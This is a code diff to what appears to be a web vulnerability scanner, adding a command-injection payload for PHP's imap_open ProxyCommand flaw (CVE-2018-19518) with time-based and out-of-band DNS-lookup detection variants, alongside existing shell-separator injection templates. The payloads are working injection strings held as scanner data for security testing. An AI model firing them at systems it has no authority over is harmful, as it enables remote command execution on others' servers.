@@ -58,7 +58,16 @@ type wrapper struct{ name, tmpl string }
 
 // replaces reports whether w's payload replaces the value rather than
 // follows it.
-func (w wrapper) replaces() bool { return strings.HasPrefix(w.name, "open-") }
+func (w wrapper) replaces() bool {
+	return strings.HasPrefix(w.name, "open-") || w.name == proxyCommand.name
+}
+
+// proxyCommand is a host name that ends with an option for the rsh or ssh
+// a client starts to reach it: PHP's imap_open puts the host in the
+// mailbox and runs rsh with it, so -oProxyCommand runs a command
+// (CVE-2018-19518). The brace closes imap_open's {host...} mailbox; the
+// command's spaces are tabs (the option's value can't hold a space).
+var proxyCommand = wrapper{"ssh-proxycommand", "x -oProxyCommand={c}}"}
 
 var posixWrappers = []wrapper{
 	{"semicolon", ";{c}"},
@@ -350,6 +359,7 @@ var timeWrappers = []struct {
 	{posixWrappers[10], "sleep {d}"},
 	// ping -n N waits about N-1 seconds; {d1} is seconds+1.
 	{windowsWrappers[0], "ping -n {d1} 127.0.0.1"},
+	{proxyCommand, "sleep\t{d}"},
 }
 
 func timeBased(ctx context.Context, env *engine.Env, p inject.Point, sh shells, array bool) *finding.Finding {
@@ -427,6 +437,9 @@ var oobWrappers = []struct {
 	{wrapper{"quote-semicolon", "';{c};'"}, false},
 	{wrapper{"dquote-semicolon", `";{c};"`}, false},
 	{wrapper{"open-pipe", "|{c}"}, false},
+	// imap_open runs rsh (ssh) and answers without waiting for the
+	// command, so a delay isn't seen: a lookup is.
+	{proxyCommand, false},
 }
 
 // oobBased runs a lookup of an out-of-band host through each separator,
@@ -459,7 +472,13 @@ func oobBased(ctx context.Context, env *engine.Env, p inject.Point, sh shells) {
 		if !ok {
 			return
 		}
-		payload = strings.ReplaceAll(w.tmpl, "{c}", "nslookup "+host+" || ping -c 1 "+host)
+		cmd := "nslookup " + host + " || ping -c 1 " + host
+		if w.name == proxyCommand.name {
+			// getent first (glibc's, where neither tool is installed);
+			// tabs for spaces, as the option's value can't hold one.
+			cmd = strings.ReplaceAll("getent hosts "+host+" || "+cmd, " ", "\t")
+		}
+		payload = strings.ReplaceAll(w.tmpl, "{c}", cmd)
 		if ex, err := send(ctx, env, p, w.wrapper, payload); err == nil {
 			sent.Sent(ex)
 		}
